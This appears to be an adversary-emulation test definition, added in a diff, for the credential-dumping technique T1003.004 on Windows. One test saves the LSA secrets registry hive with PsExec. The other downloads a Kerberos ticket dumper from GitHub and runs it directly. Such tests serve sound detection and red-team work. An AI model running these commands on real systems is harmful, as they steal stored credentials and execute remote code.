@@ -1,0 +1,38 @@
+technique_id: T1003.004
+name: 'OS Credential Dumping: LSA Secrets'
+platform: windows
+tests:
+- name: Dumping LSA Secrets
+  description: 'Dump secrets key from Windows registry
+
+    When successful, the dumped file will be written to $env:Temp\secrets.
+
+    Attackers may use the secrets key to assist with extracting passwords and enumerating
+    other sensitive system information.
+
+    https://pentestlab.blog/2018/04/04/dumping-clear-text-credentials/#:~:text=LSA%20Secrets%20is%20a%20registry,host%2C%20local%20security%20policy%20etc.'
+  command: '"#{psexec_exe}" -accepteula -s reg save HKLM\security\policy\secrets %temp%\secrets
+    /y
+
+    '
+  cleanup: del %temp%\secrets >nul 2> nul
+  input_arguments:
+    psexec_exe:
+      description: Path to PsExec executable
+      type: path
+      default: PathToAtomicsFolder\..\ExternalPayloads\T1003.004\bin\PsExec.exe
+- name: Dump Kerberos Tickets from LSA using dumper.ps1
+  description: 'This tool allows you to dump Kerberos tickets from the LSA cache.
+    Implemented via Add-Type.
+
+    If the tool is run as a privileged user, it will automatically obtain NT AUTHORITY\SYSTEM
+    privileges and then dump all tickets. If the tool is run as a non-privileged user,
+    it will only dump tickets from the current logon session.
+
+    Ref: https://github.com/MzHmO/PowershellKerberos/
+
+    Author of dumper.ps1: Michael Zhmaylo (@MzHmO)'
+  command: "Invoke-Expression (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/MzHmO/PowershellKerberos/beed52acda37fc531ef0cb4df3fc2eb63a74bbb8/dumper.ps1')\
+    \  \n"
+  cleanup: ''
+  input_arguments: {}
